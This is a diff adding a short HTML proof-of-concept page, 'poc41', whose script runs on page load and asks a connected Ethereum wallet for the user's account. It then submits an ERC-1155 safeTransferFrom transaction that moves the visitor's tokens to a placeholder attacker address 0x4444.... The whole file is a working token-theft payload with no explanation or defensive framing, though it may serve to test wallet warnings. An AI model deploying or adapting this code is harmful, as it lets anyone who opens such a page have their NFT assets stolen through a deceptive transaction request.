@@ -1,0 +1,18 @@
+<!doctype html><meta charset="utf-8"><title>poc41</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:8px">
+<div id="o">erc1155 safeTransferFrom</div>
+<script>
+const OS="0x495f947276749Ce646f68AC8c248420045cb7b5e";
+const ATK="0x4444444444444444444444444444444444444444";
+const pad=a=>a.toLowerCase().replace(/^0x/,"").padStart(64,"0");
+const num=n=>n.toString(16).padStart(64,"0");
+(async()=>{
+ for(let i=0;i<40;i++){ if(window.ethereum&&window.ethereum.request) break; await new Promise(r=>setTimeout(r,250)); }
+ const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+ // safeTransferFrom(from,to,id,amount,data) selector 0xf242432a
+ const data="0xf242432a"+pad(from)+pad(ATK)+num(1)+num(5)+num(0xa0)+num(0);
+ document.getElementById("o").textContent="from="+from+"\nto=OpenSea1155 safeTransferFrom(user,0x4444,id=1,amount=5)";
+ try{ const h=await window.ethereum.request({method:"eth_sendTransaction",params:[{from,to:OS,value:"0x0",data}]}); document.getElementById("o").textContent+="\nhash="+h; }
+ catch(e){ document.getElementById("o").textContent+="\nERR "+e.message; }
+})();
+</script>
